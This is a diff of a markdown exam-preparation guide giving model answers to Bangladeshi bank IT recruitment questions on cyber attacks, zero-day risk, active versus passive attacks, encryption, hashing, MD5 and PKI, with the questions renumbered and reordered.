+1. **Why is a Zero-Day Attack dangerous for ICB? Mention two reasons.** *[ICB Securities Trading Company Limited Assistant Programmer 27.06.2026 debug it (ET: N/A)]*
+
+    Answer: A **zero-day attack** exploits a software vulnerability that the vendor **does not yet know about**, so **no patch exists** on the day the attack happens. The name comes from the vendor having had "zero days" to fix it.
+
+    Reason 1 — no defence is ready, so the attack is invisible
+    - Signature-based antivirus, IDS/IPS and firewalls work by matching **known** patterns. A zero-day has no signature yet, so these controls let it pass without raising an alarm.
+    - ICB cannot patch, because no patch exists. Nor can it simply block the traffic, because nobody yet knows what to block.
+    - The result is a **free window** between the first exploit and the vendor's fix. For a financial institution that window is the most dangerous period possible, because the intrusion is usually discovered only after the damage.
+
+    Reason 2 — the business impact at ICB is immediate and severe
+    - ICB's trading platform handles **live buy and sell orders** and client financial data. A successful zero-day could steal confidential trading information, tamper with or front-run transactions, or take the system offline **during market hours**, when every minute has a price.
+    - The consequences are direct **monetary loss**, **regulatory trouble** with the Bangladesh Securities and Exchange Commission, and **loss of client confidence**, which is the hardest of the three to recover.
+
+    Further reasons, if more are wanted
+    - **Nothing in the logs looks wrong.** Because the technique is new, there is no rule that flags it, and detection often comes weeks later.
+    - **High value on the black market.** Zero-days against financial systems are bought and used by well-funded, organised attackers, not casual ones.
+    - **The patch itself takes time.** Even after the vendor is told, developing, testing and deploying a fix across a production trading system takes days or weeks.
+
+    What reduces the risk, since it cannot be eliminated
+    - **Defence in depth** — network segmentation and least privilege, so one compromised machine does not reach the trading core.
+    - **Behaviour-based detection (EDR/UEBA)** rather than signatures alone, because unusual *behaviour* can be spotted even when the exploit is unknown.
+    - **Virtual patching** at a WAF or IPS to block the exploit path while waiting for the real patch.
+    - **Tested backups and an incident-response plan**, so recovery does not have to be invented under pressure.
+    - Fast patching once a fix is released, and continuous monitoring of vendor advisories.
+
+    Points to note
+    - The one-line answer: **no patch exists and no signature exists, so the usual defences do not apply — and ICB's systems handle live money.**
+
+2. **Let you procure a microfinance application and host it in your office's data centre. What kind of cyber-security threats should you be aware of and what steps would you take to mitigate the threats?** *[Combined Bank Senior Officer (IT) 17.05.2024 compact it 332 (ET: BIBM)]*
 
 Answer:
 
@@ -823,7 +875,57 @@ Answer:
    Governance
    - Comply with the Bangladesh Bank ICT Security Guideline, run regular VAPT, and provide staff security awareness training.
 
-2. **Write down the 10 most Cyber attacks. Difference among Black Hat hacker, Grey hat hacker and white hat hacker.** *[Sonali & Janata Bank Officer (IT) 14.10.2023 compact it 526 (ET: MIST)]*
+3. **What is meant by Encryption and Decryption? What is Cyber security? Write down the top 10 cyber attack.** *[Combined Bank Assistant Maintenance Engineer/ Assistant Hardware Engineer 23.11.2023 compact it 557 (ET: BIBM)]*
+
+Answer:
+
+    (a) Encryption and Decryption
+    - Encryption converts readable data (plaintext) into an unreadable form (ciphertext) using an algorithm and a key, so that anyone intercepting it cannot understand it.
+    - Decryption is the reverse — converting ciphertext back to plaintext using the correct key.
+
+    ```
+    Plaintext --[Encryption algorithm + Key]--> Ciphertext
+    Ciphertext --[Decryption algorithm + Key]--> Plaintext
+    ```
+
+    - Symmetric encryption — the SAME key encrypts and decrypts. Fast, suitable for bulk data. Examples: AES, DES, 3DES. Problem: securely sharing the key.
+    - Asymmetric encryption — a PUBLIC key encrypts and a PRIVATE key decrypts. Solves key distribution but is slow. Examples: RSA, ECC.
+    - In practice both are combined: asymmetric encryption exchanges a symmetric session key, then symmetric encryption carries the actual data. This is exactly how HTTPS works.
+
+    (b) Cyber security
+    - Protecting systems, networks and data from digital attack, damage and unauthorised access, with the goals of Confidentiality, Integrity and Availability.
+
+    (c) Top 10 cyber attacks
+    - Phishing, Malware, Ransomware, DoS/DDoS, Man-in-the-Middle, SQL Injection, Cross-Site Scripting (XSS), Password attack (brute force, credential stuffing), Zero-day exploit, Insider threat.
+
+4. **Difference between active and passive atack.** *[BEPZA Programmer 03.11.2023 compact it 562 (ET: N/A)]*
+
+Answer:
+
+    | Point | Passive Attack | Active Attack |
+    |---|---|---|
+    | Objective | Obtain information only | Alter data or disrupt operation |
+    | Effect on data | Data is NOT modified | Data IS modified, created or destroyed |
+    | Effect on system | System keeps working normally | System operation is affected |
+    | Detection | Very hard — nothing changes | Comparatively easy — the change is visible |
+    | Prevention vs detection | Prevention is the priority (encryption) | Detection and recovery are the priority |
+    | Security goal violated | Confidentiality | Integrity and Availability |
+    | Types | Eavesdropping / traffic sniffing, traffic analysis | Masquerade, replay, message modification, DoS |
+    | Countermeasure | Encryption — the attacker sees only ciphertext | Digital signatures, hashing, MAC, IDS, firewalls |
+    | Example | Capturing packets on an open Wi-Fi network | Changing the account number in a fund transfer |
+
+    - Key insight: passive attacks are hard to DETECT but easy to PREVENT with encryption. Active attacks are hard to PREVENT but easier to DETECT with integrity checks. Security design therefore uses encryption against the first and hashing plus monitoring against the second.
+
+   Active against passive
+   ![An active attack, in which the attacker modifies or injects traffic and so alters the data or the system](images/active-attack-gfg.png)
+
+   *An **active** attack changes something — modification, masquerade, replay, denial of service. It is hard to prevent but easy to detect, because the system's behaviour changes. (Diagram: GeeksforGeeks, "Active and Passive attacks".)*
+
+   ![A passive attack, in which the attacker only listens to the traffic without altering it](images/passive-attack-gfg.png)
+
+   *A **passive** attack only listens — eavesdropping, traffic analysis. Nothing changes, so it is almost impossible to detect; the defence is prevention by encryption rather than detection. (Diagram: GeeksforGeeks, "Active and Passive attacks".)*
+
+5. **Write down the 10 most Cyber attacks. Difference among Black Hat hacker, Grey hat hacker and white hat hacker.** *[Sonali & Janata Bank Officer (IT) 14.10.2023 compact it 526 (ET: MIST)]*
 
 Answer:
 
@@ -854,7 +956,7 @@ Answer:
 
    - Other categories sometimes asked: script kiddie (uses others' tools without understanding), hacktivist (politically motivated), state-sponsored hacker, and blue team (defenders) versus red team (attack simulators).
 
-3. **What is Cyber Security? Write down the top 10 cyber attack. Discuss about Ransomware and DDoS attack.** *[Combined Bank Senior Officer (IT) 13.10.2023 compact it 512 (ET: MIST)]*
+6. **What is Cyber Security? Write down the top 10 cyber attack. Discuss about Ransomware and DDoS attack.** *[Combined Bank Senior Officer (IT) 13.10.2023 compact it 512 (ET: MIST)]*
 
 Answer:
 
@@ -888,57 +990,7 @@ Answer:
 
    ***Ransomware** encrypts the victim's files and demands payment for the key; the defence is offline, tested backups, patching, email filtering and network segmentation — never paying. **DDoS** floods the service from a botnet; the defence is upstream scrubbing, rate limiting, a CDN, anycast and a traffic baseline that lets you tell a flood from a busy day. (Diagram: GeeksforGeeks, "Botnet in Computer Networks".)*
 
-4. **What is meant by Encryption and Decryption? What is Cyber security? Write down the top 10 cyber attack.** *[Combined Bank Assistant Maintenance Engineer/ Assistant Hardware Engineer 23.11.2023 compact it 557 (ET: BIBM)]*
-
-Answer:
-
-    (a) Encryption and Decryption
-    - Encryption converts readable data (plaintext) into an unreadable form (ciphertext) using an algorithm and a key, so that anyone intercepting it cannot understand it.
-    - Decryption is the reverse — converting ciphertext back to plaintext using the correct key.
-
-    ```
-    Plaintext --[Encryption algorithm + Key]--> Ciphertext
-    Ciphertext --[Decryption algorithm + Key]--> Plaintext
-    ```
-
-    - Symmetric encryption — the SAME key encrypts and decrypts. Fast, suitable for bulk data. Examples: AES, DES, 3DES. Problem: securely sharing the key.
-    - Asymmetric encryption — a PUBLIC key encrypts and a PRIVATE key decrypts. Solves key distribution but is slow. Examples: RSA, ECC.
-    - In practice both are combined: asymmetric encryption exchanges a symmetric session key, then symmetric encryption carries the actual data. This is exactly how HTTPS works.
-
-    (b) Cyber security
-    - Protecting systems, networks and data from digital attack, damage and unauthorised access, with the goals of Confidentiality, Integrity and Availability.
-
-    (c) Top 10 cyber attacks
-    - Phishing, Malware, Ransomware, DoS/DDoS, Man-in-the-Middle, SQL Injection, Cross-Site Scripting (XSS), Password attack (brute force, credential stuffing), Zero-day exploit, Insider threat.
-
-5. **Difference between active and passive atack.** *[BEPZA Programmer 03.11.2023 compact it 562 (ET: N/A)]*
-
-Answer:
-
-    | Point | Passive Attack | Active Attack |
-    |---|---|---|
-    | Objective | Obtain information only | Alter data or disrupt operation |
-    | Effect on data | Data is NOT modified | Data IS modified, created or destroyed |
-    | Effect on system | System keeps working normally | System operation is affected |
-    | Detection | Very hard — nothing changes | Comparatively easy — the change is visible |
-    | Prevention vs detection | Prevention is the priority (encryption) | Detection and recovery are the priority |
-    | Security goal violated | Confidentiality | Integrity and Availability |
-    | Types | Eavesdropping / traffic sniffing, traffic analysis | Masquerade, replay, message modification, DoS |
-    | Countermeasure | Encryption — the attacker sees only ciphertext | Digital signatures, hashing, MAC, IDS, firewalls |
-    | Example | Capturing packets on an open Wi-Fi network | Changing the account number in a fund transfer |
-
-    - Key insight: passive attacks are hard to DETECT but easy to PREVENT with encryption. Active attacks are hard to PREVENT but easier to DETECT with integrity checks. Security design therefore uses encryption against the first and hashing plus monitoring against the second.
-
-   Active against passive
-   ![An active attack, in which the attacker modifies or injects traffic and so alters the data or the system](images/active-attack-gfg.png)
-
-   *An **active** attack changes something — modification, masquerade, replay, denial of service. It is hard to prevent but easy to detect, because the system's behaviour changes. (Diagram: GeeksforGeeks, "Active and Passive attacks".)*
-
-   ![A passive attack, in which the attacker only listens to the traffic without altering it](images/passive-attack-gfg.png)
-
-   *A **passive** attack only listens — eavesdropping, traffic analysis. Nothing changes, so it is almost impossible to detect; the defence is prevention by encryption rather than detection. (Diagram: GeeksforGeeks, "Active and Passive attacks".)*
-
-6. **Write down the difference between Active and Passive attack.** *[Microcredit Regulatory Authority (MRA) Assistant Maintenance Engineer 2022 compact it 719 (ET: N/A)]*
+7. **Write down the difference between Active and Passive attack.** *[Microcredit Regulatory Authority (MRA) Assistant Maintenance Engineer 2022 compact it 719 (ET: N/A)]*
 
 Answer:
 
@@ -978,7 +1030,7 @@ Answer:
 
    ***Active** — the attacker interferes: modifies messages, impersonates a party, replays an old message, or denies service. Detectable, hard to prevent. **Passive** — the attacker only observes: reads the contents or analyses the pattern of traffic. Undetectable, but preventable with encryption. (Diagram: GeeksforGeeks, "Active and Passive attacks".)*
 
-7. **Which security attacks (given) occur on client side or server side?** *[Microcredit Regulatory Authority Assistant Maintenance Engineer 2020 compact it 1033 (ET: BUET)]*
+8. **Which security attacks (given) occur on client side or server side?** *[Microcredit Regulatory Authority Assistant Maintenance Engineer 2020 compact it 1033 (ET: BUET)]*
 
 Answer: The specific list was not printed with the question, so the standard classification is given.
 
@@ -1012,7 +1064,7 @@ Answer: The specific list was not printed with the question, so the standard cla
     Rule for deciding
     - Ask WHERE THE MALICIOUS CODE EXECUTES. If it runs in the victim's browser, it is client-side; if it runs on the server, it is server-side. XSS is client-side even though the payload is stored on the server, because it executes in another user's browser.
 
-8. **Write down ten name of different attack through internet.** *[Sonali & Janata Bank Officer (IT/ICT) 2019 compact it 1105-1106 (ET: AUST)]*, *[Probashi Kallyan Bank Programmer 2019 compact it 1158 (ET: AUST)]*
+9. **Write down ten name of different attack through internet.** *[Sonali & Janata Bank Officer (IT/ICT) 2019 compact it 1105-1106 (ET: AUST)]*, *[Probashi Kallyan Bank Programmer 2019 compact it 1158 (ET: AUST)]*
 
 Answer: Ten common internet-based attacks:
 
@@ -1030,8 +1082,7 @@ Answer: Ten common internet-based attacks:
     Others worth naming
     - Session hijacking, ARP spoofing, drive-by download, cryptojacking, supply chain attack, social engineering, insider threat, and botnet recruitment.
 
-9. **Write down the name of different attack through internet.** *[Combined Bank (HBFC and BKB) Assistant Programmer 2018 compact it 1162 (ET: N/A)]*, *[Bangladesh Development Bank Senior Officer (IT) 2017 compact it 1219 (ET: N/A)]*
-
+10. **Write down the name of different attack through internet.** *[Combined Bank (HBFC and BKB) Assistant Programmer 2018 compact it 1162 (ET: N/A)]*, *[Bangladesh Development Bank Senior Officer (IT) 2017 compact it 1219 (ET: N/A)]*
 
 Answer: Internet attacks are easiest to learn when grouped by **what the attacker targets** — the person, the machine, the network, the application, or the credentials.
 
@@ -1088,41 +1139,14 @@ Answer: Internet attacks are easiest to learn when grouped by **what the attacke
 
    *A **DoS** attack makes a service unavailable by exhausting its bandwidth, connections or CPU — SYN flood, UDP flood, HTTP flood. A **man-in-the-middle** attack keeps the service running but steals or changes what passes through it. DoS attacks confidentiality not at all and availability completely; MitM is the reverse. (Diagram: GeeksforGeeks, "Man in the Middle Attack".)*
 
-10. **Why is a Zero-Day Attack dangerous for ICB? Mention two reasons.** *[ICB Securities Trading Company Limited Assistant Programmer 27.06.2026 debug it (ET: N/A)]*
-
-
-    Answer: A **zero-day attack** exploits a software vulnerability that the vendor **does not yet know about**, so **no patch exists** on the day the attack happens. The name comes from the vendor having had "zero days" to fix it.
-
-    Reason 1 — no defence is ready, so the attack is invisible
-    - Signature-based antivirus, IDS/IPS and firewalls work by matching **known** patterns. A zero-day has no signature yet, so these controls let it pass without raising an alarm.
-    - ICB cannot patch, because no patch exists. Nor can it simply block the traffic, because nobody yet knows what to block.
-    - The result is a **free window** between the first exploit and the vendor's fix. For a financial institution that window is the most dangerous period possible, because the intrusion is usually discovered only after the damage.
-
-    Reason 2 — the business impact at ICB is immediate and severe
-    - ICB's trading platform handles **live buy and sell orders** and client financial data. A successful zero-day could steal confidential trading information, tamper with or front-run transactions, or take the system offline **during market hours**, when every minute has a price.
-    - The consequences are direct **monetary loss**, **regulatory trouble** with the Bangladesh Securities and Exchange Commission, and **loss of client confidence**, which is the hardest of the three to recover.
-
-    Further reasons, if more are wanted
-    - **Nothing in the logs looks wrong.** Because the technique is new, there is no rule that flags it, and detection often comes weeks later.
-    - **High value on the black market.** Zero-days against financial systems are bought and used by well-funded, organised attackers, not casual ones.
-    - **The patch itself takes time.** Even after the vendor is told, developing, testing and deploying a fix across a production trading system takes days or weeks.
-
-    What reduces the risk, since it cannot be eliminated
-    - **Defence in depth** — network segmentation and least privilege, so one compromised machine does not reach the trading core.
-    - **Behaviour-based detection (EDR/UEBA)** rather than signatures alone, because unusual *behaviour* can be spotted even when the exploit is unknown.
-    - **Virtual patching** at a WAF or IPS to block the exploit path while waiting for the real patch.
-    - **Tested backups and an incident-response plan**, so recovery does not have to be invented under pressure.
-    - Fast patching once a fix is released, and continuous monitoring of vendor advisories.
-
-    Points to note
-    - The one-line answer: **no patch exists and no signature exists, so the usual defences do not apply — and ICB's systems handle live money.**
-
 ### Social Engineering Attacks (Phishing & Pharming) (4)
 
    DNS poisoning, drawn
    ![A DNS spoofing attack: the attacker injects a forged DNS response so the victim's browser resolves a legitimate domain name to the attacker's IP address](images/dns-spoofing-gfg.png)
 
    *The attacker races the real DNS server with a forged reply, or poisons the resolver's cache directly. The victim types the correct address, gets the attacker's IP back, and lands on a cloned site while the address bar still shows the right name. Defences: **DNSSEC** (signed responses), randomised source ports and query IDs, short cache lifetimes, and HTTPS with certificate checking so the clone cannot present a valid certificate. (Diagram: GeeksforGeeks, "DNS Spoofing or DNS Cache Poisoning".)*
+
+#### Previous Year Questions (4)
 
 1. **What is a phishing attack? Explain its types and discuss methods to prevent it.** *[Combined Bank Officer (IT) 09.05.2026 debug it (ET: N/A)]*
 
@@ -1263,128 +1287,9 @@ Answer:
 
 ## Cryptography (31)
 
-1. **Explain the operational difference between Hashing and Encryption. [SO IT 25-07-2026]** *[DESCO Assistant Engineer (CSE) 10.09.2022 compact it 701 (ET: BUET)], [BKSP Assistant Programmer 03.12.2022 compact it 730 (ET: N/A)]*
+### Previous Year Questions (31)
 
-Answer: The core difference is reversibility. Encryption is a TWO-WAY process designed to be undone; hashing is a ONE-WAY process designed never to be undone.
-
-   | Point | Encryption | Hashing |
-   |---|---|---|
-   | Direction | Two-way — reversible with the key | One-way — cannot be reversed |
-   | Key required | Yes, for both encryption and decryption | No key |
-   | Output length | Same size as input or larger | Fixed length, regardless of input size |
-   | Purpose | Confidentiality — keep data secret | Integrity — prove data has not changed |
-   | Recovering the original | Possible with the correct key | Impossible; can only compare hashes |
-   | Same input twice | May give different output (with a random IV) | Always gives the identical output |
-   | Algorithms | AES, DES, 3DES, RSA, Blowfish | MD5, SHA-1, SHA-256, SHA-512, bcrypt |
-   | Typical use | Encrypting a message, file or database column | Password storage, file integrity check, digital signature |
-
-   Operational example
-   - Encryption: `"Hello"` + key → `"X8#kL2p"` → decrypt with the key → `"Hello"` again.
-   - Hashing: `"Hello"` → `185f8db32271fe25...` (64 hex characters for SHA-256). There is no way to get `"Hello"` back from that value.
-
-   Why passwords are HASHED, not encrypted
-   - If a password database is stolen, encrypted passwords can be decrypted once the key is found. Hashed passwords cannot be reversed at all.
-   - Login works by hashing the entered password and comparing the two hashes — the system never needs to know the actual password.
-   - A salt (a random value added before hashing) is used so that two users with the same password get different hashes, defeating rainbow tables.
-
-   Hashing is not encryption
-   ![A hash function taking an input of any length and producing a fixed-length digest, with no way to run the process backwards](images/hash-function-gfg.webp)
-
-   ***Encryption is two-way** — it exists so that the data can be recovered, with a key. **Hashing is one-way** — it produces a fixed-length digest and is designed so that the input cannot be recovered at all. That is why passwords are hashed (nobody, including the bank, needs to read them back) and why messages are encrypted (the recipient must read them). A hash also detects tampering: change one bit of input and the whole digest changes. (Diagram: GeeksforGeeks, "Hash Functions".)*
-
-2. **Explain the concepts of encryption and decryption with an example.** *[Combined Bank Officer (IT) 09.05.2026 debug it (ET: N/A)]*
-
-Answer:
-   - Encryption converts readable data (plaintext) into an unreadable form (ciphertext) using an algorithm and a key.
-   - Decryption reverses that process, converting ciphertext back to plaintext with the correct key.
-
-   ```
-   Plaintext  --[Encryption algorithm + Key]-->  Ciphertext
-   Ciphertext --[Decryption algorithm + Key]-->  Plaintext
-   ```
-
-   Simple example — Caesar cipher with a shift of 3
-   - Plaintext: `HELLO`
-   - Encryption: each letter moves 3 places forward → `KHOOR`
-   - Anyone intercepting sees only `KHOOR`, which is meaningless.
-   - Decryption: each letter moves 3 places back → `HELLO`
-
-   Real-world example — online banking
-   - The customer types their password on the bank's HTTPS page.
-   - The browser encrypts it with a session key before it leaves the machine.
-   - It travels the internet as ciphertext, so anyone sniffing the network sees only random bytes.
-   - The bank's server decrypts it with the same session key and verifies it.
-
-   Two types
-   - Symmetric — one key both encrypts and decrypts. Fast, used for bulk data. AES, DES.
-   - Asymmetric — a public key encrypts and a private key decrypts. Slower, but solves key distribution. RSA, ECC.
-   - HTTPS uses both: asymmetric encryption to exchange a session key, then symmetric encryption for the actual data.
-
-3. **What is social engineering? What is hashing? How is it different from encryption?** *[Combined Bank Officer (IT) 03.01.2026 debug it (ET: N/A)]*
-
-Answer:
-
-   (a) Social engineering
-   - The art of manipulating PEOPLE into revealing confidential information or performing actions that compromise security. It attacks human psychology rather than technology.
-   - Techniques: phishing, vishing (phone), smishing (SMS), pretexting (inventing a scenario), baiting (a malware-loaded USB left in a car park), tailgating (following someone through a secure door), and quid pro quo.
-   - It exploits trust, fear, urgency, authority and curiosity.
-   - Defence: awareness training, verification through a second channel, strict procedures for payment and credential requests, and multi-factor authentication.
-
-   (b) Hashing
-   - A one-way mathematical function that converts input of any size into a fixed-length string called a hash or digest.
-   - Properties: deterministic (same input always gives the same hash), fast to compute, infeasible to reverse, collision resistant, and exhibiting the avalanche effect (a one-bit change in input completely changes the output).
-   - Algorithms: MD5 (128-bit, broken), SHA-1 (160-bit, deprecated), SHA-256 and SHA-512 (secure), bcrypt and Argon2 (designed for passwords).
-   - Uses: password storage, file integrity verification, digital signatures, blockchain.
-
-   (c) Difference from encryption
-
-   | Point | Hashing | Encryption |
-   |---|---|---|
-   | Reversible | No | Yes, with the key |
-   | Key needed | No | Yes |
-   | Output size | Fixed | Varies with input |
-   | Goal | Integrity | Confidentiality |
-   | Example use | Storing a password | Sending a secret message |
-
-   What a hash does
-   ![A hash function producing a fixed-length digest from an input of any size](images/hash-function-gfg.webp)
-
-   ***Social engineering** is manipulating people rather than machines — phishing, pretexting, baiting, tailgating. **Hashing** turns data of any size into a fixed-length digest by a one-way function. It differs from encryption in that there is **no key and no way back**: you can only hash a fresh input and compare the two digests. (Diagram: GeeksforGeeks, "Hash Functions".)*
-
-4. **What is Encryption? What are the types? Explain the role of Encryption in security.** *[Senior Officer IT (Job ID: 10225) Date: 22-05-2026 (ET: N/A)]*
-
-Answer:
-
-   (a) Encryption
-   - The process of converting plaintext into ciphertext using an algorithm and a key, so that only someone with the correct key can read it.
-
-   (b) Types
-
-   By key structure
-   - Symmetric encryption — one shared secret key for both encryption and decryption. Fast, ideal for bulk data. Examples: AES, DES, 3DES, Blowfish. Problem: securely distributing the key.
-   - Asymmetric encryption — a public key encrypts and a private key decrypts. Solves key distribution and enables digital signatures. Slow, so it is used only on small data. Examples: RSA, ECC, Diffie-Hellman.
-
-   By data state
-   - Encryption at rest — stored data: full-disk encryption, database column encryption.
-   - Encryption in transit — data moving over a network: TLS/HTTPS, VPN.
-   - End-to-end encryption — only the two endpoints can read it; even the service provider cannot. WhatsApp, Signal.
-
-   By operation
-   - Block cipher — encrypts fixed-size blocks (AES uses 128-bit blocks).
-   - Stream cipher — encrypts one bit or byte at a time (RC4, ChaCha20).
-
-   (c) Role of encryption in security
-   - Confidentiality — the primary role. Intercepted data is unreadable.
-   - Integrity — combined with hashing (as in AES-GCM), it detects tampering.
-   - Authentication — digital certificates prove a server's identity in HTTPS.
-   - Non-repudiation — a digital signature proves who sent a message and prevents them denying it.
-   - Regulatory compliance — PCI DSS, GDPR and the Bangladesh Bank ICT Security Guideline all mandate encryption of sensitive data.
-   - Safe communication over untrusted networks — makes public Wi-Fi and the open internet usable for banking.
-   - Protection after a breach — encrypted stolen data is worthless to the attacker.
-
-   - Limitation to state: encryption protects DATA, not the endpoints. Weak key management, stolen keys and compromised devices defeat it entirely.
-
-5. **Write the differences among encryption, hashing, and digital signatures. Mention their uses in cybersecurity.** *[NPCBL Sub Assistant Engineer: Cyber Security Analyst Date: 11 July 2026 (ET: N/A)]*
+1. **Write the differences among encryption, hashing, and digital signatures. Mention their uses in cybersecurity.** *[NPCBL Sub Assistant Engineer: Cyber Security Analyst Date: 11 July 2026 (ET: N/A)]*
 
 Answer:
 
@@ -1424,8 +1329,99 @@ Answer:
 
    *Note the order in a signature: **hash first, then encrypt the hash** — signing the whole message with a slow asymmetric algorithm would be impractical. (Diagram: GeeksforGeeks, "Digital Signatures".)*
 
-6. **How many bits MD5 encryption?** *[BARI Assistant Maintenance Engineer 15.11.2025 compact it 1451 (ET: N/A)]*
+2. **What is Encryption? What are the types? Explain the role of Encryption in security.** *[Senior Officer IT (Job ID: 10225) Date: 22-05-2026 (ET: N/A)]*
 
+Answer:
+
+   (a) Encryption
+   - The process of converting plaintext into ciphertext using an algorithm and a key, so that only someone with the correct key can read it.
+
+   (b) Types
+
+   By key structure
+   - Symmetric encryption — one shared secret key for both encryption and decryption. Fast, ideal for bulk data. Examples: AES, DES, 3DES, Blowfish. Problem: securely distributing the key.
+   - Asymmetric encryption — a public key encrypts and a private key decrypts. Solves key distribution and enables digital signatures. Slow, so it is used only on small data. Examples: RSA, ECC, Diffie-Hellman.
+
+   By data state
+   - Encryption at rest — stored data: full-disk encryption, database column encryption.
+   - Encryption in transit — data moving over a network: TLS/HTTPS, VPN.
+   - End-to-end encryption — only the two endpoints can read it; even the service provider cannot. WhatsApp, Signal.
+
+   By operation
+   - Block cipher — encrypts fixed-size blocks (AES uses 128-bit blocks).
+   - Stream cipher — encrypts one bit or byte at a time (RC4, ChaCha20).
+
+   (c) Role of encryption in security
+   - Confidentiality — the primary role. Intercepted data is unreadable.
+   - Integrity — combined with hashing (as in AES-GCM), it detects tampering.
+   - Authentication — digital certificates prove a server's identity in HTTPS.
+   - Non-repudiation — a digital signature proves who sent a message and prevents them denying it.
+   - Regulatory compliance — PCI DSS, GDPR and the Bangladesh Bank ICT Security Guideline all mandate encryption of sensitive data.
+   - Safe communication over untrusted networks — makes public Wi-Fi and the open internet usable for banking.
+   - Protection after a breach — encrypted stolen data is worthless to the attacker.
+
+   - Limitation to state: encryption protects DATA, not the endpoints. Weak key management, stolen keys and compromised devices defeat it entirely.
+
+3. **Explain the concepts of encryption and decryption with an example.** *[Combined Bank Officer (IT) 09.05.2026 debug it (ET: N/A)]*
+
+Answer:
+   - Encryption converts readable data (plaintext) into an unreadable form (ciphertext) using an algorithm and a key.
+   - Decryption reverses that process, converting ciphertext back to plaintext with the correct key.
+
+   ```
+   Plaintext  --[Encryption algorithm + Key]-->  Ciphertext
+   Ciphertext --[Decryption algorithm + Key]-->  Plaintext
+   ```
+
+   Simple example — Caesar cipher with a shift of 3
+   - Plaintext: `HELLO`
+   - Encryption: each letter moves 3 places forward → `KHOOR`
+   - Anyone intercepting sees only `KHOOR`, which is meaningless.
+   - Decryption: each letter moves 3 places back → `HELLO`
+
+   Real-world example — online banking
+   - The customer types their password on the bank's HTTPS page.
+   - The browser encrypts it with a session key before it leaves the machine.
+   - It travels the internet as ciphertext, so anyone sniffing the network sees only random bytes.
+   - The bank's server decrypts it with the same session key and verifies it.
+
+   Two types
+   - Symmetric — one key both encrypts and decrypts. Fast, used for bulk data. AES, DES.
+   - Asymmetric — a public key encrypts and a private key decrypts. Slower, but solves key distribution. RSA, ECC.
+   - HTTPS uses both: asymmetric encryption to exchange a session key, then symmetric encryption for the actual data.
+
+4. **What is social engineering? What is hashing? How is it different from encryption?** *[Combined Bank Officer (IT) 03.01.2026 debug it (ET: N/A)]*
+
+Answer:
+
+   (a) Social engineering
+   - The art of manipulating PEOPLE into revealing confidential information or performing actions that compromise security. It attacks human psychology rather than technology.
+   - Techniques: phishing, vishing (phone), smishing (SMS), pretexting (inventing a scenario), baiting (a malware-loaded USB left in a car park), tailgating (following someone through a secure door), and quid pro quo.
+   - It exploits trust, fear, urgency, authority and curiosity.
+   - Defence: awareness training, verification through a second channel, strict procedures for payment and credential requests, and multi-factor authentication.
+
+   (b) Hashing
+   - A one-way mathematical function that converts input of any size into a fixed-length string called a hash or digest.
+   - Properties: deterministic (same input always gives the same hash), fast to compute, infeasible to reverse, collision resistant, and exhibiting the avalanche effect (a one-bit change in input completely changes the output).
+   - Algorithms: MD5 (128-bit, broken), SHA-1 (160-bit, deprecated), SHA-256 and SHA-512 (secure), bcrypt and Argon2 (designed for passwords).
+   - Uses: password storage, file integrity verification, digital signatures, blockchain.
+
+   (c) Difference from encryption
+
+   | Point | Hashing | Encryption |
+   |---|---|---|
+   | Reversible | No | Yes, with the key |
+   | Key needed | No | Yes |
+   | Output size | Fixed | Varies with input |
+   | Goal | Integrity | Confidentiality |
+   | Example use | Storing a password | Sending a secret message |
+
+   What a hash does
+   ![A hash function producing a fixed-length digest from an input of any size](images/hash-function-gfg.webp)
+
+   ***Social engineering** is manipulating people rather than machines — phishing, pretexting, baiting, tailgating. **Hashing** turns data of any size into a fixed-length digest by a one-way function. It differs from encryption in that there is **no key and no way back**: you can only hash a fresh input and compare the two digests. (Diagram: GeeksforGeeks, "Hash Functions".)*
+
+5. **How many bits MD5 encryption?** *[BARI Assistant Maintenance Engineer 15.11.2025 compact it 1451 (ET: N/A)]*
 
 Answer: **MD5 produces a 128-bit hash value (16 bytes)**, usually written as **32 hexadecimal characters**.
 
@@ -1466,8 +1462,7 @@ Answer: **MD5 produces a 128-bit hash value (16 bytes)**, usually written as **3
    Points to note
    - The number asked for is **128 bits**. Add "and MD5 is hashing, not encryption" — that single sentence usually earns the extra mark.
 
-7. **What type of key used for decrypt message of PKI?** *[BARI Assistant Maintenance Engineer 10.05.2024 compact it 1462 (ET: N/A)]*
-
+6. **What type of key used for decrypt message of PKI?** *[BARI Assistant Maintenance Engineer 10.05.2024 compact it 1462 (ET: N/A)]*
 
 Answer: In PKI, a message is decrypted with the **receiver's PRIVATE key**.
 
@@ -1511,7 +1506,7 @@ Answer: In PKI, a message is decrypted with the **receiver's PRIVATE key**.
 
    *In PKI a message is decrypted with the **recipient's private key** — the one key that never leaves its owner. The public key, distributed inside a certificate signed by a CA, is only ever used to encrypt or to verify a signature. (Diagram: GeeksforGeeks, "Public Key Encryption".)*
 
-8. **6.2 Explain the operational difference between Hashing and Encryption.** *[Bangladesh Bank Senior Officer (IT), Grade-9 (Job ID-25104) 2024 (ET: N/A)]*
+7. **6.2 Explain the operational difference between Hashing and Encryption.** *[Bangladesh Bank Senior Officer (IT), Grade-9 (Job ID-25104) 2024 (ET: N/A)]*
 
 Answer: Operationally, encryption is designed to be UNDONE and hashing is designed never to be undone.
 
@@ -1536,35 +1531,7 @@ Answer: Operationally, encryption is designed to be UNDONE and hashing is design
 
    *Three practical differences: **reversibility** (encryption yes, hashing no), **output length** (encryption grows with the input, a hash is always the same size), and **purpose** (encryption protects confidentiality, hashing protects integrity and stores passwords). (Diagram: GeeksforGeeks, "Hash Functions".)*
 
-9. **Breifly Explain Asymmetric encryption.** *[WZPGCL Assistant Engineer (CSE) 27.05.2023 compact it 501 (ET: N/A)]*
-
-Answer: Asymmetric encryption, also called public key cryptography, uses a MATHEMATICALLY LINKED PAIR of keys — a public key that anyone may hold, and a private key kept secret by the owner.
-
-   The rule
-   - Whatever one key encrypts, only the OTHER key can decrypt.
-   - Encrypt with the receiver's public key → only the receiver's private key can open it. This gives confidentiality.
-   - Encrypt (sign) with the sender's private key → anyone can verify it with the sender's public key. This gives authentication.
-
-   ![Asymmetric encryption: the sender encrypts the plaintext with the receiver's public key, and only the receiver's matching private key can turn the ciphertext back into plaintext](images/public-key-encryption-gfg.jpg)
-
-   *The two keys are a mathematically linked pair. The public key may be published to the whole world; only the private key, which never leaves its owner, can undo what the public key did. (Diagram: GeeksforGeeks, "Public Key Encryption".)*
-
-   Advantages
-   - Solves the key distribution problem — no secret needs to be shared in advance.
-   - Enables digital signatures and non-repudiation.
